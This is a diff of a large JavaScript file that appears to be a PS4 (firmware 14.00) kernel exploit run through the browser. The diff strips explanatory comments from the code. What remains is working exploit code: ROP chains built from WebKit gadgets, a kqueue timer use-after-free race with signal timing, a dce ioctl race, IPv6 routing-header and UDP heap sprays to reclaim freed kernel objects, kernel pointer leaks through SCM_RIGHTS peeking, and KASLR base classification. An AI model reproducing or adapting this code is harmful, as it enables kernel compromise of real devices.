-                // Default to zero so the old unpinned 68-call estimate can
-                // never accidentally fire a signal before EV_DELETE.
+
+
+
                 const DEFAULT_GO_LEAD_CALLS = 0;
-                // getpid is only a coarse early release.  The serialized TSC
-                // lower/upper contexts remain the sole DELETE time selector.
+
+
                 const TARGET_RELEASE_NS = HRT_PHASE_RELEASE_MAX_NS;
                 if (!HRT_A4_LIVE_ENABLED)
                     return { proof: "HRT-UAF-WRITE-A4", passed: false,
@@ -15355,9 +15355,9 @@ function makeRpc(worker) {
                         residualUseNs: attestedResidualUseNs,
                         requiredMaximumNs: 24000,
                         absoluteWindowNs: HRT_A4_MAX_ADD_BRACKET_NS };
-                // All attestations are single-use even if a later preflight
-                // fails.  A fresh WINDOW-PROBE must precede recalibration and
-                // the dispatch guard must be measured last.
+
+
+
                 hrtVerifiedPhase = null;
                 hrtVerifiedWindow = null;
                 hrtVerifiedA4DispatchGuard = null;
@@ -15453,8 +15453,8 @@ function makeRpc(worker) {
                         * HRT_A4_DELETE_MIN_NS / 1000000000);
                     tscNominalUpperCycles = Math.floor(tscFrequency
                         * HRT_A4_DELETE_MAX_NS / 1000000000);
-                    // Stop selecting DELETE this many conservatively measured
-                    // cycles before the nominal pre-add+430 us upper bound.
+
+
                     tscUpperCycles = tscNominalUpperCycles
                         - dispatchGuardGate.guardCycles;
                     if (!Number.isSafeInteger(tscLowerCycles)
@@ -15497,7 +15497,7 @@ function makeRpc(worker) {
                     }
                 };
 
-                // Allocate and pre-touch every user object before creating HRT.
+
                 const sa = alloc(0x20), oldSa = alloc(0x20);
                 const sigMask = alloc(0x10), tid = alloc(8);
                 const savedMask = alloc(0x10), oneMask = alloc(0x10);
@@ -15617,8 +15617,8 @@ function makeRpc(worker) {
                     workerKillRc[i].dv.setUint32(0, 0x7f7f7f7f, true);
 
                 put(sa.dv, 0, G.POP_RAX_RET.add32(1));
-                sa.dv.setUint32(8, 0, true); // caught, no SA_RESTART
-                // Relative bintime = 400 us.
+                sa.dv.setUint32(8, 0, true);
+
                 bt.dv.setUint32(8, 0xeb1c432c, true);
                 bt.dv.setUint32(12, 0x001a36e2, true);
                 const initKev = function (rec, flags, data) {
@@ -15627,16 +15627,16 @@ function makeRpc(worker) {
                     rec.dv.setUint16(10, flags, true);
                     if (data) put(rec.dv, 16, data);
                 };
-                // Disable atomically with ADD.  This prevents a failed
-                // follow-up EV_DISABLE from ever leaving an enabled stale
-                // knote that its callback could enqueue after detach.
+
+
+
                 initKev(addKev, EV_ADD | EV_ONESHOT | EV_DISABLE, bt.addr);
                 initKev(deleteKev, EV_DELETE, 0);
-                drainReq.dv.setUint32(8, 2000000, true); // bounded 2 ms
-                // 72 bytes => malloc-128, but stops before embedded task+0x48.
-                rthdr.dv.setUint8(1, 8); // (8 + 1) * 8 = 72
-                rthdr.dv.setUint8(2, 0); // type 0
-                rthdr.dv.setUint8(3, 4); // type-0 requires segleft == len/2
+                drainReq.dv.setUint32(8, 2000000, true);
+
+                rthdr.dv.setUint8(1, 8);
+                rthdr.dv.setUint8(2, 0);
+                rthdr.dv.setUint8(3, 4);
                 for (let o = 8; o + 4 <= RTHDR_LEN; o += 4)
                     rthdr.dv.setUint32(o, 0x51525354, true);
                 rthdr.dv.setUint32(FLAGS_OFF, FLAGS_BEFORE, true);
@@ -15779,10 +15779,10 @@ function makeRpc(worker) {
                         stage = "core-not-in-saved-mask"; throw new Error(stage);
                     }
 
-                    // Pin both native streams to the same core.  The main
-                    // stream runs FIFO 0x100 and the worker FIFO 0x101, so a
-                    // released worker cannot run until the main stream blocks
-                    // in EV_DELETE.  This replaces the cross-core wake race.
+
+
+
+
                     workerReadCtx = makeCtx("hrt-a4-worker-aff-read", 0x4000);
                     if (!workerReadCtx) {
                         stage = "worker-affinity-read-context";
@@ -15805,8 +15805,8 @@ function makeRpc(worker) {
                     if (!workerReadResult.done)
                         workerReadResult = await waitTask(workerReadTask, 2200);
                     if (!workerReadResult.done) {
-                        // Never submit the risk Worker behind a read whose
-                        // completion cannot be established on this page.
+
+
                         pageReloadRequired = true;
                         hrtPinnedPhaseUnknown = true;
                         stage = "worker-scheduling-read-unknown";
@@ -15847,9 +15847,9 @@ function makeRpc(worker) {
                     if (evf < 0) { stage = "evf-create"; throw new Error(stage); }
 
                     if (forcedFireCount !== null) {
-                        // The fresh same-core phase attestation supplied this
-                        // early-release count.  WINDOW-PROBE may use a separate
-                        // count because it proves a different transaction.
+
+
+
                         calibration = {
                             proof: "HRT-FORCED-PHASE-RELEASE-COUNT",
                             passed: true,
@@ -15898,8 +15898,8 @@ function makeRpc(worker) {
                     };
                     const zeroBranch = function (continueStart,
                                                 abortStart) {
-                        // RAX is the native return.  ADD establishes ZF;
-                        // abort is the fall-through/default selection.
+
+
                         return [
                             T.popRcx, 0, T.add,
                             T.popRax, T.popRdx,
@@ -15911,7 +15911,7 @@ function makeRpc(worker) {
                     };
                     const belowBranch = function (continueStart,
                                                  abortStart) {
-                        // CF=1 selects continuation; CF=0 pivots to abort.
+
                         return [
                             T.popRax, T.popRsp,
                             T.popRcx, T.popRdx,
@@ -15921,9 +15921,9 @@ function makeRpc(worker) {
                         ];
                     };
                     const lowerDispatch = function (readyStart) {
-                        // CF=1 (early) consumes readyStart as a dummy and
-                        // falls through to the next single-use check.  Once
-                        // CF=0, POP_RSP pivots to the upper-bound context.
+
+
+
                         return [
                             T.popRax, T.popRsp,
                             T.popRcx, T.popRdx,
@@ -15970,10 +15970,10 @@ function makeRpc(worker) {
                             || !workerNoSignalCtx) {
                         stage = "risk-context"; throw new Error(stage);
                     }
-                    // No timeout in the armed transaction.  Every pre-fire
-                    // abort path SETs bit 1, so the worker is releasable; a
-                    // timeout here would create a TOCTOU where its
-                    // unconditional suffix signals before main EV_DELETE.
+
+
+
+
                     const waitGate = { id: evf,
                         outPattern: evfOutPattern,
                         timeoutUsec: null,
@@ -15997,9 +15997,9 @@ function makeRpc(worker) {
                         checkPriority: nativePrioCheckRc
                     };
 
-                    // Build terminal contexts first.  Embedded stack starts are
-                    // immutable after this point; later contexts may reference
-                    // them but never change their instruction counts.
+
+
+
                     let preAbortBuild = chain(preHrtAbortCtx);
                     preAbortBuild = appendHrtNativeScheduleLeave(
                         preAbortBuild, CURRENT_TID, savedMask, savedPrio,
@@ -16020,10 +16020,10 @@ function makeRpc(worker) {
                            postAbortDone.targetIdx);
                     const postAbortStart = ctxStart(postHrtAbortCtx);
 
-                    // The delete context owns the only delete record and its
-                    // first native call is EV_DELETE.  All phase markers and
-                    // the last upper-bound check live in the preceding context
-                    // so the checked edge has no intervening call.
+
+
+
+
                     let deleteBuild = chain(deleteCtx)
                         .args([kq, deleteKev.addr, 1, 0, 0, 0])
                         .call(stubAddr.get(SYS.kevent))
@@ -16046,11 +16046,11 @@ function makeRpc(worker) {
                            deleteDone.targetIdx);
                     const deleteStart = ctxStart(deleteCtx);
 
-                    // The selected marker is set before the final TSC sample.
-                    // A normal late result clears it before taking the post-HRT
-                    // abort edge.  If execution faults in between, the marker
-                    // remains set and cleanup conservatively treats the state
-                    // as an ambiguous post-delete transaction.
+
+
+
+
+
                     const finalLateAbortInsts = [
                         T.popRax, 0,
                         T.popRdi, deleteSelectedWord.addr, T.store,
@@ -16068,7 +16068,7 @@ function makeRpc(worker) {
                     appendSerializedTsc(finalUpperInsts);
                     finalUpperInsts.push(
                         T.popRdi, tscRecord.addr.add32(0x30), T.store,
-                        // [RDI+0x10] is record+0x18 (guarded upper).
+
                         T.popRdi, tscRecord.addr.add32(0x08), T.sub
                     );
                     Array.prototype.push.apply(finalUpperInsts,
@@ -16098,7 +16098,7 @@ function makeRpc(worker) {
                     appendSerializedTsc(upperInsts);
                     upperInsts.push(
                         T.popRdi, tscRecord.addr.add32(0x28), T.store,
-                        // [RDI+0x10] is record+0x18 (guarded upper).
+
                         T.popRdi, tscRecord.addr.add32(0x08), T.sub
                     );
                     Array.prototype.push.apply(upperInsts,
@@ -16172,8 +16172,8 @@ function makeRpc(worker) {
                         T.popRdi, tscRecord.addr.add32(0x08), T.store,
                         T.popRcx, new int64(tscLowerCycles >>> 0, 0), T.add,
                         T.popRdi, tscRecord.addr.add32(0x10), T.store,
-                        // lower - upper: CF=1 iff the conservative bracket
-                        // still contains at least one TSC tick.
+
+
                         T.popRdi, tscRecord.addr.add32(0x08), T.sub
                     );
                     Array.prototype.push.apply(postAddInsts,
@@ -16351,15 +16351,15 @@ function makeRpc(worker) {
                         throw new Error(stage);
                     }
 
-                    // Main and worker share one core, but main FIFO 0x100
-                    // outranks worker FIFO 0x101.  The worker first proves that
-                    // EVF_WAIT returned normally, DELETE was selected, and the
-                    // main chain has not recorded its return.  Only that exact
-                    // state reaches thr_kill; every other path restores worker
-                    // scheduling without sending a signal.  No syscall or
-                    // clock sample is permitted between the last state gate and
-                    // thr_kill.  This removes the former clock_gettime window in
-                    // which the normal HRT task could wake and preempt main.
+
+
+
+
+
+
+
+
+
                     let workerNoSignalBuild = chain(workerNoSignalCtx)
                         .store(workerSignalSuppressed.addr, 1);
                     workerNoSignalBuild = appendHrtNativeScheduleLeave(
@@ -16380,8 +16380,8 @@ function makeRpc(worker) {
                         .call(stubAddr.get(SYS.thr_kill))
                         .saveRax(workerKillRc[0].addr)
                         .store(workerKillReturned.addr, 1)
-                        // Post-kill telemetry is outside the critical path;
-                        // one RET keeps the second call slot SysV-aligned.
+
+
                         .rawRepeat(G.POP_RAX_RET.add32(1), 1)
                         .args([CLOCK_MONOTONIC, workerSignalTs[0].addr])
                         .call(stubAddr.get(SYS.clock_gettime))
@@ -16427,14 +16427,14 @@ function makeRpc(worker) {
                         workerWorkPrio, workerEnterRc, workerCheckMask,
                         workerCheckPrio, workerPinDone, nativeReady,
                         waitGate, sink)
-                        // Publish every exit from EVF_WAIT.  If this happens
-                        // before main reaches DELETE, either rendezvous memcmp
-                        // sees the marker and takes the fail-closed abort edge.
+
+
+
                         .store(workerPostGo.addr, 1)
                         .store(workerGateStage.addr, 1)
-                        // The stage marker overwrites RAX, so re-test the
-                        // saved EVF_WAIT result from memory: 0-[rc] is zero
-                        // only for the accepted rc==0 path.
+
+
+
                         .rawList([
                             T.popRax, 0,
                             T.popRdi, evfWaitRc.addr.sub32(0x10), T.sub
@@ -16499,10 +16499,10 @@ function makeRpc(worker) {
                         throw new Error(stage);
                     }
 
-                    // All native contexts now exist.  Only now install the
-                    // caught handler and start the Worker's single native
-                    // transaction.  Main's brief realtime JS preflight is
-                    // performed only after the Worker is verified parked.
+
+
+
+
                     r = sc(SYS.sigaction, SIGWINCH,
                            sa.addr, oldSa.addr).i32;
                     if (r !== 0) {
@@ -16564,10 +16564,10 @@ function makeRpc(worker) {
                         throw new Error(stage);
                     }
 
-                    // Fail closed on the main thread: no HRT is armed until
-                    // affinity and FIFO 0x100 have both been applied and read
-                    // back exactly.  triggerPrepared is synchronous and is
-                    // called below without an event-loop/await boundary.
+
+
+
+
                     mainSchedulingTouched = true;
                     mainSetAffinityResult = setAffinity(oneMask);
                     mainSetAffRc.dv.setInt32(
@@ -16694,9 +16694,9 @@ function makeRpc(worker) {
                         && bytesEqual(workerRestoredPrio,
                                       workerSavedPrio, 4);
 
-                    // Keep the caught handler installed until the worker has
-                    // finished and give the one caught standard signal a
-                    // bounded opportunity to finish delivery before restore.
+
+
+
                     if (workerComplete) drainResult = invoke(function () {
                         drainRem.u8.fill(0);
                         return sc(SYS.nanosleep, drainReq.addr,
@@ -16704,8 +16704,8 @@ function makeRpc(worker) {
                     });
 
                     if (nativeDeleteSelected) {
-                        // Give the stale task a bounded chance to execute, then
-                        // read each live routing header back through the kernel.
+
+
                         for (let round = 0; round < 20
                                 && winnerIndices.length === 0; round++) {
                             readbackRounds = round + 1;
@@ -16738,13 +16738,13 @@ function makeRpc(worker) {
                         if (winnerIndices.length === 1) {
                             winner = winnerIndices[0];
 
-                            // The marker is written near the start of the callback.
-                            // kern_kevent with zero changes and zero output events
-                            // still takes/releases the owning kqueue lock for its
-                            // reference bookkeeping, but its scan early-exits
-                            // before allocating a scan-marker KNOTE.  Observing the
-                            // marker first, then taking this lock, fences every
-                            // remaining callback access before cleanup.
+
+
+
+
+
+
+
                             taskBarrier = invoke(function () {
                                 return sc(SYS.kevent, kq, 0, 0,
                                           0, 0, 0).i32;
@@ -16776,9 +16776,9 @@ function makeRpc(worker) {
                     operationError = (e && e.message) ? e.message : String(e);
                     if (!stage) stage = "exception: " + operationError;
                 } finally {
-                    // Phase markers are written natively.  Only the exact
-                    // ADD-error tuple is eligible for pre-HRT cleanup; every
-                    // ambiguous fired state is handled as potentially live.
+
+
+
                     if (riskFired) {
                         nativeHrtAdded
                             = (p.read4(hrtAddedWord.addr) >>> 0) === 1;
@@ -16796,11 +16796,11 @@ function makeRpc(worker) {
                             && !nativeDeleteSelected
                             && nativeAbortCode !== HRT_A4_ABORT.NONE;
                     }
-                    // Recover/read back main scheduling before any abort SET
-                    // can release the Worker.  The worker's native gates route
-                    // every non-selected/already-returned release to no-signal
-                    // restoration.
-                    // On the normal path the native leave already restored it.
+
+
+
+
+
                     if (savedAffValid)
                         restoreAffinity = setAffinity(savedMask);
                     if (savedPrioValid)
@@ -16808,10 +16808,10 @@ function makeRpc(worker) {
                     if (savedAffValid && savedPrioValid)
                         restoredReadback = verifyAttrs(savedMask, savedPrio);
 
-                    // If the main chain was not fired (or returned before SET),
-                    // release the already-issued native waiter.  Never queue a
-                    // second Worker RPC: enter, wait, action and restoration
-                    // are one native transaction.
+
+
+
+
                     if (syncTask && (!workerResult || !workerResult.done)) {
                         if (evf >= 0) {
                             try { sc(SYS.evf_set, evf, 1); } catch (_) {}
@@ -16835,9 +16835,9 @@ function makeRpc(worker) {
                     else
                         workerSchedulingRestored = true;
 
-                    // Only the selected/not-returned gate can reach thr_kill.
-                    // Drain before restoring the caught handler whenever that
-                    // one-shot native worker is known to have completed.
+
+
+
                     if (installed && workerTaskDispatched && workerComplete
                             && !drainResult)
                         drainResult = invoke(function () {
@@ -16879,9 +16879,9 @@ function makeRpc(worker) {
                                 hrtPinnedPhaseUnknown = true;
                             }
                         } else {
-                            // No HRT object was created, so a WebProcess reload
-                            // is sufficient.  Keep the event and handler live
-                            // until process teardown releases the Worker.
+
+
+
                             pageReloadRequired = true;
                             hrtPinnedPhaseUnknown = true;
                         }
@@ -16896,17 +16896,17 @@ function makeRpc(worker) {
                                 || (!!handlerCleanup
                                     && handlerCleanup.rc === 0));
                         if (!preFireCleanupVerified) {
-                            // No HRT object was armed, but leaked descriptors,
-                            // an event flag, or a caught handler make same-page
-                            // reuse unsafe and must not look like clean abort.
+
+
+
                             pageReloadRequired = true;
                             hrtPinnedPhaseUnknown = true;
                         }
                     } else if (postHrtAbort) {
-                        // ADD succeeded, but a later native gate rejected the
-                        // transaction before DELETE.  close(kq) would detach
-                        // the HRT knote, so retain it exactly as an ambiguous
-                        // post-HRT object.  No socket was sprayed on this path.
+
+
+
+
                         cleanupDeferred = true;
                         hrtDeferredState = true;
                         if (kq >= 0) hrtDeferredKqs.push(kq);
@@ -16925,8 +16925,8 @@ function makeRpc(worker) {
                             hrtPinnedPhaseUnknown = true;
                         }
                     } else if (taskKnownDone) {
-                        // Quiesce and close the owning kqueue before freeing the
-                        // RTHDR allocation that overlapped the stale h object.
+
+
                         if (kq >= 0) kqCleanup = invoke(function () {
                             return sc(SYS.close, kq).i32;
                         });
@@ -16960,13 +16960,13 @@ function makeRpc(worker) {
                         if (kq >= 0) hrtDeferredKqs.push(kq);
                         for (let i = 0; i < sockets.length; i++)
                             hrtDeferredFds.push(sockets[i]);
-                        // Keep every socket and the handler live.  Closing an
-                        // unidentified overlap could free beneath the task.
+
+
                     }
 
-                    // Do not allow another same-page attempt if either thread
-                    // may still carry modified scheduling state, even when all
-                    // kernel objects were otherwise cleaned successfully.
+
+
+
                     const mainSchedulingUnsafe = savedAffValid
                         && savedPrioValid && (!restoredReadback
                             || !restoredReadback.affinityMatches
@@ -16992,8 +16992,8 @@ function makeRpc(worker) {
                     hrtA4TransactionActive = false;
                 }
 
-                // Formatting is deliberately deferred until main scheduling
-                // has been restored; keep the FIFO pre-pivot window minimal.
+
+
                 if (mainPreflightAffinityResult
                         && mainPreflightPriorityResult)
                     requestedReadback = {
@@ -17029,9 +17029,9 @@ function makeRpc(worker) {
                 const tscGuardedWindowPassed = tscAddBracketCycles !== null
                     && tscAddBracketCycles
                         < tscUpperCycles - tscLowerCycles;
-                // The only worker clock sample is deliberately after
-                // thr_kill.  Eligibility is attested by native state markers,
-                // not by a syscall placed before the signal request.
+
+
+
                 const workerKillReturnNs = readI32(workerClockRc[0]) === 0
                     ? readNs(workerSignalTs[0]) : null;
                 const killReturnFromFirstRendezvousClockNs = clocksOk
@@ -17302,9 +17302,9 @@ function makeRpc(worker) {
                             && !workerSchedulingRestored))
                 };
             };
-            // Memory-safe HRT prerequisite check. This never creates an HRT
-            // knote and never enters the detach/free path. It only verifies
-            // that a caught SIGALRM interrupts a bounded 200 ms nanosleep.
+
+
+
             const hrtSignalProof = function () {
                 const SIGALRM = 14, ITIMER_REAL = 0, EINTR = 4;
                 const sa = alloc(0x20), oldSa = alloc(0x20);
@@ -17314,17 +17314,17 @@ function makeRpc(worker) {
                 it.u8.fill(0); disarm.u8.fill(0);
                 req.u8.fill(0); rem.u8.fill(0);
 
-                // POP_RAX; RET starts with 0x58, so +1 is a plain RET in RX
-                // WebKit text. Returning from the handler reaches sigtramp.
-                put(sa.dv, 0, G.POP_RAX_RET.add32(1));
-                sa.dv.setUint32(8, 0, true); // no SA_RESTART
 
-                // itimerval: repeating SIGALRM every 30 ms. Repeating avoids
-                // a false negative if the first alarm lands before nanosleep.
-                it.dv.setUint32(8, 30000, true);  // it_interval.tv_usec
-                it.dv.setUint32(24, 30000, true); // it_value.tv_usec
-                // timespec: bounded 200 ms sleep.
-                req.dv.setUint32(8, 200000000, true); // tv_nsec
+
+                put(sa.dv, 0, G.POP_RAX_RET.add32(1));
+                sa.dv.setUint32(8, 0, true);
+
+
+
+                it.dv.setUint32(8, 30000, true);
+                it.dv.setUint32(24, 30000, true);
+
+                req.dv.setUint32(8, 200000000, true);
 
                 const errorFn = libkernelBase.add32(off.k__error);
                 const getErrno = function () {
@@ -17352,18 +17352,18 @@ function makeRpc(worker) {
                         expected: "rc=-1 errno=4 elapsed about 30ms"
                     };
                 } finally {
-                    // Always cancel a pending timer and restore the old action.
+
                     try { sc(SYS.setitimer, ITIMER_REAL, disarm.addr, 0); } catch (_) {}
                     if (installed) {
                         try { sc(SYS.sigaction, SIGALRM, oldSa.addr, 0); } catch (_) {}
                     }
                 }
             };
-            // PS4-only kernel heap pointer disclosure through the native
-            // AF_UNIX SCM_RIGHTS representation. MSG_PEEK copies the queued
-            // control message without externalizing its struct file pointers
-            // back into integer descriptors. This is a read-only witness: no
-            // HRT object, race, UAF, raw syscall, or kernel write is involved.
+
+
+
+
+
             const scmPeekProof = function () {
                 const AF_UNIX = 1, MSG_PEEK = 2;
                 const SCM_RIGHTS = 1, PASSED = 4;
@@ -17439,8 +17439,8 @@ function makeRpc(worker) {
                         passedFds.push(fd);
                     }
 
-                    // PS4 cmsghdr is 16-byte aligned. Four integer fds occupy
-                    // 16 bytes, so the outgoing cmsg length is 16 + 16 = 32.
+
+
                     sendCtrl.dv.setUint32(0, 0x20, true);
                     sendCtrl.dv.setUint32(4, SOL_SOCKET, true);
                     sendCtrl.dv.setUint32(8, SCM_RIGHTS, true);
@@ -17479,9 +17479,9 @@ function makeRpc(worker) {
                         }
                     }
 
-                    // Consume the same queued message normally. The AF_UNIX
-                    // externalizer turns each internal file pointer back into
-                    // a new integer fd, all of which are closed below.
+
+
+
                     const drainCtrl = alloc(0x80);
                     drainCtrl.u8.fill(0);
                     const drainMsg = makeMsg(drainCtrl, drainCtrl.len);
@@ -17536,7 +17536,7 @@ function makeRpc(worker) {
                     if (right >= 0) try { sc(SYS.close, right); } catch (_) {}
                 }
             };
-            // wire the Poops worker so a 2nd thread can fire syscalls (for the dce op0||op1 race)
+
             let fireWorkerAsync = null, workerRet = null;
             try {
                 worker = new Worker("rpc_worker.js?v=fw1400_01");
@@ -17576,8 +17576,8 @@ function makeRpc(worker) {
                     } else mark("REPL-WORKER", "marker-walk-failed (single-thread REPL)");
                 } else mark("REPL-WORKER", "transfer-failed (single-thread REPL)");
             } catch (e) { mark("REPL-WORKER", "ERR " + (e && e.message ? e.message : e)); }
-            // dce race: worker fires op1(1,id) ~concurrently with main op0(0,id). preSpin getpid
-            // ticks let op0 publish first. Returns {op0,op1}. Tune inline via eval for timing.
+
+
             const hx = function (dv, off) { return (dv.getUint32(off + 4, true) >>> 0).toString(16) + "_" + (dv.getUint32(off, true) >>> 0).toString(16); };
             const raceDce = function (id, preSpin) {
                 if (!fireWorkerAsync) return "NO-WORKER";
@@ -17586,13 +17586,13 @@ function makeRpc(worker) {
                 const t = fireWorkerAsync(SYS.ioctl, [dfd, 0xC0588212, d1.addr]);
                 for (let i = 0; i < (preSpin | 0); i++) sc(SYS.getpid);
                 const r0 = sc(SYS.ioctl, dfd, 0xC0588212, d0.addr).i32;
-                // op0 copies [obj+0x10]->d0+8, [obj+0x18]->d0+0x10; read them back = benign UAF-read witness
+
                 return t.then(function () { return { op0: r0, op1: workerRet().i32, l10: hx(d0.dv, 8), l18: hx(d0.dv, 16) }; });
             };
-            // How wide is the op0 window? sub_8271AF00 msleeps 100 ticks ("dceffmmi") only
-            // when it has to wait; otherwise it does the work inline and returns straight
-            // away. Timing op0 on its own is the difference between a ~100ms window we can
-            // stroll into and a ~1ms one we have to hunt. No race, nothing freed early.
+
+
+
+
             const timeOp0 = function (id) {
                 const d = alloc(0x58); d.dv.setUint32(0, 0, true); d.dv.setUint32(4, id >>> 0, true);
                 const t0 = Date.now();
@@ -17600,55 +17600,55 @@ function makeRpc(worker) {
                 const ms = Date.now() - t0;
                 return { op0: r, ms: ms, cleanup: dceop(1, id), l10: hx(d.dv, 8), l18: hx(d.dv, 16) };
             };
-            // Correct-direction race. raceDce put op0 on the main thread, but op0 is the
-            // side that PARKS inside the window, so the main thread was never free to time
-            // op1 against it -- preSpin there only made op1 arrive even earlier, which is
-            // exactly the op1=-1 (id not published yet) we measured. Here the worker runs
-            // op0 and parks; the main thread is free, so preSpin genuinely delays the free.
+
+
+
+
+
             const roleSwap = function (id, preSpin) {
                 if (!fireWorkerAsync) return "NO-WORKER";
                 const a = alloc(0x58); a.dv.setUint32(0, 0, true); a.dv.setUint32(4, id >>> 0, true);
                 const b = alloc(0x58); b.dv.setUint32(0, 1, true); b.dv.setUint32(4, id >>> 0, true);
-                const t = fireWorkerAsync(SYS.ioctl, [dfd, 0xC0588212, a.addr]); // worker: create + park
-                for (let i = 0; i < (preSpin | 0); i++) sc(SYS.getpid);          // main: let it publish
-                const r1 = sc(SYS.ioctl, dfd, 0xC0588212, b.addr).i32;           // main: free in-window
+                const t = fireWorkerAsync(SYS.ioctl, [dfd, 0xC0588212, a.addr]);
+                for (let i = 0; i < (preSpin | 0); i++) sc(SYS.getpid);
+                const r1 = sc(SYS.ioctl, dfd, 0xC0588212, b.addr).i32;
                 return t.then(function () {
                     return { id: id, spin: preSpin | 0, op0: workerRet().i32, op1: r1,
                              l10: hx(a.dv, 8), l18: hx(a.dv, 16) };
                 });
             };
-            // Sweep preSpin, fresh id per attempt: a missed op1 leaks its object and the
-            // id-dedup will not hand that id back. op1==0 means the free landed inside the
-            // window; l10/l18 diverging from 8000/4000 means op0 then read the freed slot.
-            // Keep the sweep short -- every hit is a live UAF, and only op0 taking its
-            // failure path (which frees again) turns that into a reboot.
+
+
+
+
+
             const scanRace = async function (baseId, spins) {
                 const rows = []; let id = (baseId | 0) || 0x20;
                 for (let i = 0; i < spins.length && id <= 0xFF; i++, id++)
                     rows.push(await roleSwap(id, spins[i]));
                 return rows;
             };
-            // ---- bucket-2048 RTHDR groom to reclaim the freed dce obj (obj=malloc 0x630) ----
-            // rthdr type0: byte1=n*2 (len), byte3=n (segleft), optlen=8+16n; n=127 -> optlen 2040 -> bucket-2048.
+
+
             let rSocks = null;
             const rOpen = function (n) { rSocks = []; for (let i = 0; i < (n | 0); i++) { const f = sc(SYS.socket, 28, 2, 0).i32; if (f >= 0) rSocks.push(f); } return rSocks.length; };
             const rBuf = function (mLo, mHi) {
                 const b = alloc(2040); b.u8.fill(0);
-                b.dv.setUint8(1, 254); b.dv.setUint8(3, 127); // ip6r_len=254, segleft=127
+                b.dv.setUint8(1, 254); b.dv.setUint8(3, 127);
                 for (let o = 0x10; o + 8 <= 2040; o += 8) { b.dv.setUint32(o, mLo >>> 0, true); b.dv.setUint32(o + 4, mHi >>> 0, true); }
                 return b;
             };
             const rSpray = function (mLo, mHi) { let ok = 0; if (rSocks) { const b = rBuf(mLo, mHi); for (let i = 0; i < rSocks.length; i++) if (sc(SYS.setsockopt, rSocks[i], 41, 51, b.addr, 2040).i32 === 0) ok++; } return ok; };
             const rFree = function () { let n = 0; if (rSocks) for (let i = 0; i < rSocks.length; i++) if (sc(SYS.setsockopt, rSocks[i], 41, 51, 0, 0).i32 === 0) n++; return n; };
-            // ---- persistent general-UMA-512 groom (FW 14.00 static ABI) ------
-            // udp_ctloutput level=17/name=128 retains a user-selected 1..512-byte
-            // M_UDPSDAT allocation on an unconnected IPv4 UDP socket.  This is a
-            // normal allocation/free primitive, not a UAF.  Keep it REPL-only and
-            // capped.  The first device run opened 16/16 sockets, but its SETs
-            // all failed because the old scratch address was 127.0.0.1, which
-            // FW 14.00 rejects explicitly.  The corrected TEST-NET-1 helper was
-            // device-confirmed on 2026-09-20: sizes 257/300/512, 16/16 live
-            // allocations, an 8-hole/refill cycle, and complete cleanup all passed.
+
+
+
+
+
+
+
+
+
             let u512Socks = [], u512Live = [], u512Scratch = null;
             let u512CleanupUncertain = false;
             const u512Open = function (n) {
@@ -17667,10 +17667,10 @@ function makeRpc(worker) {
                 if (u512Scratch) return u512Scratch;
                 const opt = alloc(0x28), sa = alloc(0x10), data = alloc(0x200);
                 opt.u8.fill(0); sa.u8.fill(0); data.u8.fill(0);
-                sa.u8[0] = 0x10; sa.u8[1] = 2;       // BSD sockaddr_in / AF_INET
-                sa.u8[2] = 0x13; sa.u8[3] = 0x37;   // non-zero network-order port
-                // TEST-NET-1 is non-zero, non-loopback, and not globally routed.
-                // FW 14.00 rejects 127.0.0.1 exactly before allocating udpsdat.
+                sa.u8[0] = 0x10; sa.u8[1] = 2;
+                sa.u8[2] = 0x13; sa.u8[3] = 0x37;
+
+
                 sa.u8[4] = 192; sa.u8[5] = 0; sa.u8[6] = 2; sa.u8[7] = 1;
                 u512Scratch = { opt: opt, sa: sa, data: data };
                 return u512Scratch;
@@ -17735,9 +17735,9 @@ function makeRpc(worker) {
                     if (sc(SYS.close, u512Socks[i]).i32 === 0) closed++;
                     else fail++;
                 }
-                // close(2) removes a valid descriptor from the table before
-                // closef can report a later error.  Never retry by number: it
-                // could have been reused for an unrelated object by then.
+
+
+
                 u512Socks = []; u512Live = [];
                 if (fail) u512CleanupUncertain = true;
                 return { closed: closed, fail: fail,
@@ -17751,35 +17751,35 @@ function makeRpc(worker) {
                          deviceProof: "DEVICE-CONFIRMED-2026-09-20",
                          primitive: "NORMAL-GROOM-NOT-UAF" };
             };
-            // controlled-reclaim witness: worker=op0(create+park), main frees then sprays marker into the slot,
-            // worker's op0 wakes and leaks [obj+0x10]/[obj+0x18] = our marker if we own the freed 2048 slot.
+
+
             const reclaimLeak = function (id, preSpin, mLo, mHi) {
                 if (!fireWorkerAsync) return "NO-WORKER";
                 if (!rSocks || !rSocks.length) return "NO-RSOCKS(call rOpen(256))";
                 mLo = (mLo === undefined ? 0x41414141 : mLo) >>> 0; mHi = (mHi === undefined ? 0x41414141 : mHi) >>> 0;
                 const dOp0 = alloc(0x58); dOp0.dv.setUint32(0, 0, true); dOp0.dv.setUint32(4, id >>> 0, true);
                 const dOp1 = alloc(0x58); dOp1.dv.setUint32(0, 1, true); dOp1.dv.setUint32(4, id >>> 0, true);
-                const t = fireWorkerAsync(SYS.ioctl, [dfd, 0xC0588212, dOp0.addr]); // worker: create + park in wait
-                for (let i = 0; i < (preSpin | 0); i++) sc(SYS.getpid);              // let worker publish+unlock
-                const r1 = sc(SYS.ioctl, dfd, 0xC0588212, dOp1.addr).i32;           // main: free the published obj
-                const nrec = rSpray(mLo, mHi);                                       // main: reclaim slot w/ marker
+                const t = fireWorkerAsync(SYS.ioctl, [dfd, 0xC0588212, dOp0.addr]);
+                for (let i = 0; i < (preSpin | 0); i++) sc(SYS.getpid);
+                const r1 = sc(SYS.ioctl, dfd, 0xC0588212, dOp1.addr).i32;
+                const nrec = rSpray(mLo, mHi);
                 return t.then(function () { return { op0: workerRet().i32, op1: r1, rec: nrec, l10: hx(dOp0.dv, 8), l18: hx(dOp0.dv, 16) }; });
             };
             const KL_CLASS = function (hi, lo) {
                 hi >>>= 0; lo >>>= 0;
                 if (hi === 0 && lo === 0) return "zero";
                 if (hi === 0xffffffff) {
-                    // Named sentinels first. These are two independent dwords that
-                    // happen to sit next to each other, not addresses.
+
+
                     if (lo === 0x00000000) return "sentinel(0,-1)";
                     if (lo === 0xffffffff) return "sentinel(-1,-1)";
-                    // Kernel-image KASLR is not confined to low32 nibbles 8/9.
-                    // A fresh FW14 boot produced 0xffffffffd7560754 in all 14
-                    // RTM+0x20 slots; subtracting the exact AIO lock-name RVA
-                    // 0x798754 yields the canonical, 0x4000-aligned base
-                    // 0xffffffffd6dc8000.  Treat the whole canonical
-                    // 0xffffffffxxxxxxxx half as IMAGE and let each anchor
-                    // proof enforce its exact RVA/alignment predicates.
+
+
+
+
+
+
+
                     return "IMAGE";
